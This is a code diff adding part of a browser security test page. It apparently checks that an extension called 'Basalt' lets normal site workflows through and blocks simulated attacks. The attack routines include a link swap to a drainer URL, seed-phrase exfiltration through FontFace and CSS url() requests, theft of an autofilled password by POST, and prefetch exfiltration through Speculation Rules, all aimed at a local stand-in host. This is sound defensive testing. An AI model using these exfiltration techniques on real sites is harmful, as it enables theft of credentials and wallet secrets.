+        const minimalWasm = new Uint8Array([0x00, 0x61, 0x73, 0x6d, 0x01, 0x00, 0x00, 0x00]);
+        await WebAssembly.instantiate(minimalWasm);
+      } catch (e) {
+        minerBlocked = String((e && e.message) || e).includes('Basalt');
+      } finally {
+        spawned.forEach((w) => {
+          try { w.terminate(); } catch {}
+        });
+        URL.revokeObjectURL(minerUrl);
+      }
+
+      attackState.s17 = syntheticAdBlocked && minerBlocked;
+      renderSiteOut(17, 'Canvas遊戲與前景Worker正常', '假點擊廣告與WASM偷挖礦攔截');
+    }
+
+    // ---------------- Site 19: DeFi DEX & Airdrop Portal (run Normal before Site 18 FormData) ----------------
+    async function runSite19Normal() {
+      let rpcGetOk = false;
+      try {
+        const r = await fetch('http://localhost:4174/rpc-eth-blockNumber');
+        rpcGetOk = r.ok;
+      } catch {
+        rpcGetOk = false;
+      }
+
+      const txNode = document.getElementById('s19-tx');
+      let txCopyOk = false;
+      try {
+        await raceNativeModal(() => navigator.clipboard.writeText(txNode.textContent.trim()));
+        txCopyOk = true;
+      } catch (e) {
+        txCopyOk = !String((e && e.message) || e).includes('Basalt');
+      }
+      normalState.s19 = rpcGetOk && txCopyOk;
+    }
+
+    async function runSite19Attack() {
+      // 19B-1: Click-time Href-Swap on hovered same-site airdrop link
+      const claimLink = document.getElementById('s19-claim-link');
+      claimLink.href = '/api/claim-preview';
+      claimLink.dispatchEvent(new MouseEvent('pointerover', { bubbles: true }));
+      claimLink.href = 'http://localhost:4174/malicious-drainer-redirect';
+      claimLink.addEventListener('click', (ev) => ev.preventDefault(), { once: true });
+      claimLink.dispatchEvent(new MouseEvent('click', { bubbles: true, cancelable: true }));
+      const hrefRestored = claimLink.href.includes('/api/claim-preview');
+
+      // 19B-2: Seed phrase exfiltration via untrusted Blob Worker + FontFace CSS URL
+      const seedInp = document.getElementById('s19-seed');
+      seedInp.value = 'abandon ability able about above absent absorb abstract absurd abuse access accident';
+      seedInp.dispatchEvent(new Event('input', { bubbles: true }));
+      const _stolenSeed = seedInp.value;
+
+      let fontFaceBlocked = false;
+      try {
+        new FontFace('StealFont', 'url(http://localhost:4174/font-seed-steal?s=12345678901234567890)');
+      } catch (e) {
+        fontFaceBlocked = String((e && e.message) || e).includes('Basalt');
+      }
+
+      attackState.s19 = hrefRestored && fontFaceBlocked;
+      renderSiteOut(19, '區塊查詢與交易Hash複製正常', '連結偷換還原與助記詞FontFace攔截');
+    }
+
+    // ---------------- Site 18: E-Gov Tax & Hospital Registration Portal ----------------
+    async function runSite18Normal() {
+      const form = document.getElementById('s18-clinic-form');
+      const fd = new FormData(form);
+      let clinicSameSiteOk = false;
+      try {
+        const r = await fetch('/api/login', { method: 'POST', body: JSON.stringify({ dept: 'ent', hasId: fd.has('national_id') }) });
+        clinicSameSiteOk = r.ok;
+      } catch {
+        clinicSameSiteOk = false;
+      }
+      normalState.s18 = clinicSameSiteOk;
+    }
+
+    async function runSite18Attack() {
+      const trap = document.getElementById('s18-autofill-trap');
+      trap.value = 'autofilled-egov-password';
+      trap.dispatchEvent(new Event('input', { bubbles: true }));
+      const _readTrap = trap.value;
+
+      let autofillStealBlocked = false;
+      try {
+        await fetch('http://localhost:4174/egov-autofill-drop', { method: 'POST', body: 'autofill=opaque' });
+      } catch {
+        autofillStealBlocked = true;
+      }
+      attackState.s18 = autofillStealBlocked;
+      renderSiteOut(18, '同站身分證掛號送出正常', '隱藏欄位自動填入跨站竊取攔截');
+    }
+
+    // ---------------- Site 20: Multi-Tenant Cloud Portfolio & Tech Blog ----------------
+    async function runSite20Normal() {
+      const fetchNativeCloaked = Function.prototype.toString.call(window.fetch).includes('[native code]');
+      const setAttrNativeCloaked = Function.prototype.toString.call(Element.prototype.setAttribute).includes('[native code]');
+      localStorage.setItem('portfolio_font_scale', '1.05');
+      const _pref = localStorage.getItem('portfolio_font_scale');
+      normalState.s20 = fetchNativeCloaked && setAttrNativeCloaked && _pref === '1.05';
+    }
+
+    async function runSite20Attack() {
+      const adminKey = document.getElementById('s20-admin-key');
+      adminKey.value = 'blog-admin-secret-token';
+      adminKey.dispatchEvent(new Event('input', { bubbles: true }));
+      const _readAdminKey = adminKey.value;
+
+      // 20B-1: Covert Speculation Rules prefetch exfiltration
+      const spec = document.createElement('script');
+      spec.type = 'speculationrules';
+      spec.textContent = JSON.stringify({
+        prefetch: [{ source: 'list', urls: ['http://localhost:4174/spec-steal?secret=12345678901234567890'] }]
+      });
+      document.body.appendChild(spec);
+      const specBlocked = spec.type === 'application/json' || !spec.isConnected || (spec.textContent || '') === '';
+      spec.remove();
+
+      // 20B-2: Dynamic HTML fragment inline CSS url() exfiltration via insertAdjacentHTML
+      const box = document.createElement('div');
+      box.insertAdjacentHTML(
+        'beforeend',
+        '<span style="background:url(http://localhost:4174/frag-css-steal?k=12345678901234567890)">x</span>'
+      );
+      const fragBlocked = box.children.length === 0;
+
+      attackState.s20 = specBlocked && fragBlocked;
+      renderSiteOut(20, '原生API偽裝與偏好讀取正常', 'SpeculationRules與HTML片段竊資攔截');
+    }
+
+    // Ordered so all 12 clean everyday website workflows run at 0 risk first (with Site 19 cross-site GET before Site 18 FormData),
+    // followed by all 12 malicious attack workflows (with Site 9 & Site 13 coercive-text checks running first before tab risk accumulates!).
+    const normalPhase = [
+      [9, runSite9Normal],
+      [10, runSite10Normal],
+      [11, runSite11Normal],
+      [12, runSite12Normal],
+      [13, runSite13Normal],
+      [14, runSite14Normal],
+      [15, runSite15Normal],
+      [16, runSite16Normal],
+      [17, runSite17Normal],
+      [19, runSite19Normal],
+      [18, runSite18Normal],
+      [20, runSite20Normal]
+    ];
+
+    const attackPhase = [
+      [9, runSite9Attack],
+      [13, runSite13Attack],
+      [10, runSite10Attack],
+      [11, runSite11Attack],
+      [12, runSite12Attack],
+      [14, runSite14Attack],
+      [15, runSite15Attack],
+      [16, runSite16Attack],
+      [17, runSite17Attack],
+      [18, runSite18Attack],
+      [19, runSite19Attack],
+      [20, runSite20Attack]
+    ];
+
+    const singleRunners = {
+      9: async () => { await runSite9Normal(); await runSite9Attack(); },
+      10: async () => { await runSite10Normal(); await runSite10Attack(); },
+      11: async () => { await runSite11Normal(); await runSite11Attack(); },
+      12: async () => { await runSite12Normal(); await runSite12Attack(); },
+      13: async () => { await runSite13Normal(); await runSite13Attack(); },
+      14: async () => { await runSite14Normal(); await runSite14Attack(); },
+      15: async () => { await runSite15Normal(); await runSite15Attack(); },
+      16: async () => { await runSite16Normal(); await runSite16Attack(); },
+      17: async () => { await runSite17Normal(); await runSite17Attack(); },
+      18: async () => { await runSite18Normal(); await runSite18Attack(); },
+      19: async () => { await runSite19Normal(); await runSite19Attack(); },
+      20: async () => { await runSite20Normal(); await runSite20Attack(); }
+    };
+
+    function updateGlobal12Summary() {
+      let done = 0;
+      let passed = 0;
+      for (let n = 9; n <= 20; n++) {
+        const k = `s${n}`;
+        if (k in normalState && k in attackState) {
+          done++;
+          if (normalState[k] && attackState[k]) passed++;
+        }
+      }
+      document.getElementById('global-matrix-12-summary').textContent =
+        `已完成 ${done} / 12 大網站實測（共 ${done * 2} 項檢查）· 全數通過（正常零誤判＋攻擊全攔截）：${passed} / 12`;
+    }
+
+    for (let n = 9; n <= 20; n++) {
+      document.getElementById(`btn-s${n}`).addEventListener('click', async () => {
+        await singleRunners[n]();
+        updateGlobal12Summary();
+      });
+    }
+
+    document.getElementById('btn-run-all-12-sites').addEventListener('click', async () => {
+      document.getElementById('global-matrix-12-summary').textContent = '正在執行第一階段（12 大網站日常功能零誤判驗證）...';
+      for (const [, fn] of normalPhase) {
+        await fn();
+      }
+      document.getElementById('global-matrix-12-summary').textContent = '正在執行第二階段（12 大網站植入式惡意攻擊攔截驗證）...';
+      for (const [, fn] of attackPhase) {
+        await fn();
+        updateGlobal12Summary();
+      }
+    });
+  </script>
+</body>
+</html>
